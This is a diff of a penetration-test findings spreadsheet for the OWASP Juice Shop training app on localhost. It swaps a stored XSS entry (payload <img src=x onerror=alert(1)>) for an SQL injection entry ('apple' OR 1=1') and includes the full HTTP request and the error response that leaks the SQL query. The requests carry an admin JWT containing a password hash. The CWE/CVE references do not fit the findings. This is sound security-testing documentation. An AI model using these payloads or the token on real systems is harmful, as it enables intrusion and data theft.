@@ -1,23 +1,44 @@
 Application,Observations,Tool,#,Severity,Summary,Implication,Recommendation,Fix status,Instance Details,Hosts,References,Metadata,Comment
-agentic_trace,Stored XSS,Manual Testing,8,High,"Stored XSS vulnerability exits in product review parameter,",User can store arbitary JavaScript in database using product review field. This JavaScript will render everytime when review section will be loaded.,Sanitize user input brefore storing it in database.,Open,,Juice Shop,CWE-310; CVE-2010-3332,"Authenticated Required=Yes,
-URL=http://127.0.0.1:3000","PUT /rest/products/6/reviews HTTP/1.1
+agentic_trace,Stack Trace Disclosure,Manual Testing,9,High,Stack trace disclosure due to improper error handling,SQL injection in search bar  triggered an error that revealed the database name and the location of the error.,"Sanitize user input brefore querying the database. Set proper error handling,",Open,,Juice Shop,CWE-310; CVE-2010-3332,"Authenticated Required=Yes,
+URL=http://127.0.0.1:3000","Request:
+GET /rest/products/search?q=apple'+OR+1%3d1 HTTP/1.1
 Host: 127.0.0.1:3000
-Content-Length: 63
 sec-ch-ua-platform: ""Windows""
 Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJzdGF0dXMiOiJzdWNjZXNzIiwiZGF0YSI6eyJpZCI6MSwidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImFkbWluQGp1aWNlLXNoLm9wIiwicGFzc3dvcmQiOiIwMTkyMDIzYTdiYmQ3MzI1MDUxNmYwNjlkZjE4YjUwMCIsInJvbGUiOiJhZG1pbiIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIiLCJwcm9maWxlSW1hZ2UiOiJhc3NldHMvcHVibGljL2ltYWdlcy91cGxvYWRzL2RlZmF1bHRBZG1pbi5wbmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMDQtMDYgMTk6MjY6NTQuNDI4ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMDQtMDYgMTk6MjY6NTQuNDI4ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImlhdCI6MTc3NTk1MDUzNn0.c2XzUK8Kg23xaQ6HPcV06Ttp-FDXFeptsKCYvD87JA2RziBlZIfKtIjFF9wO961SRC7mm0UprwfRRykZ3vsUSq1WLZmD7mjesp-UY0n0woU_SCvQPhMTmKP3r06-m7aRY5Vit03CJhpsentsVEoz_OiOQHfSZeZCJ0GoGwDu-nY
 Accept-Language: en-US,en;q=0.9
-sec-ch-ua: ""Not-A.Brand"";v=""24"", ""Chromium"";v=""146""
-sec-ch-ua-mobile: ?0
-User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36
 Accept: application/json, text/plain, */*
-Content-Type: application/json
-Origin: http://127.0.0.1:3000
+sec-ch-ua: ""Not-A.Brand"";v=""24"", ""Chromium"";v=""146""
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36
+sec-ch-ua-mobile: ?0
 Sec-Fetch-Site: same-origin
 Sec-Fetch-Mode: cors
 Sec-Fetch-Dest: empty
 Referer: http://127.0.0.1:3000/
 Accept-Encoding: gzip, deflate, br
-Cookie: language=en; welcomebanner_status=dismiss; cookieconsent_status=dismiss; token=eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJzdGF0dXMiOiJzdWNjZXNzIiwiZGF0YSI6eyJpZCI6MSwidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImFkbWluQGp1aWNlLXNoLm9wIiwicGFzc3dvcmQiOiIwMTkyMDIzYTdiYmQ3MzI1MDUxNmYwNjlkZjE4YjUwMCIsInJvbGUiOiJhZG1pbiIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIiLCJwcm9maWxlSW1hZ2UiOiJhc3NldHMvcHVibGljL2ltYWdlcy91cGxvYWRzL2RlZmF1bHRBZG1pbi5wbmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMDQtMDYgMTk6MjY6NTQuNDI4ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMDQtMDYgMTk6MjY6NTQuNDI4ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImlhdCI6MTc3NTk1MDUzNn0.c2XzUK8Kg23xaQ6HPcV06Ttp-FDXFeptsKCYvD87JA2RziBlZIfKtIjFF9wO961SRC7mm0UprwfRRykZ3vsUSq1WLZmD7mjesp-UY0n0woU_SCvQPhMTmKP3r06-m7aRY5Vit03CJhpsentsVEoz_OiOQHfSZeZCJ0GoGwDu-nY; continueCode=YaoKypMRlJ9bBE75XDQVZgnGQXIbS9cRRhmzdv21x3eqmzO8r6wLkPjWN4YR
+Cookie: language=en; welcomebanner_status=dismiss; cookieconsent_status=dismiss; continueCode=YaoKypMRlJ9bBE75XDQVZgnGQXIbS9cRRhmzdv21x3eqmzO8r6wLkPjWN4YR
+If-None-Match: W/""354c-pcsZtbxZKzD+pB4DGOmSClBO1Us""
 Connection: keep-alive
 
-{""message"":""<img src=x onerror=alert(1)>"",""author"":""Anonymous""}"
+Response: 
+HTTP/1.1 500 Internal Server Error
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Vary: Accept-Encoding
+Date: Sun, 12 Apr 2026 16:42:05 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Content-Length: 349
+
+{
+  ""error"": {
+    ""message"": ""SQLITE_ERROR: near \""' OR 1=1%'\"": syntax error"",
+    ""stack"": ""Error: SQLITE_ERROR: near \""' OR 1=1%'\"": syntax error"",
+    ""errno"": 1,
+    ""code"": ""SQLITE_ERROR"",
+    ""sql"": ""SELECT * FROM Products WHERE ((name LIKE '%apple' OR 1=1%' OR description LIKE '%apple' OR 1=1%') AND deletedAt IS NULL) ORDER BY name""
+  }
+}"
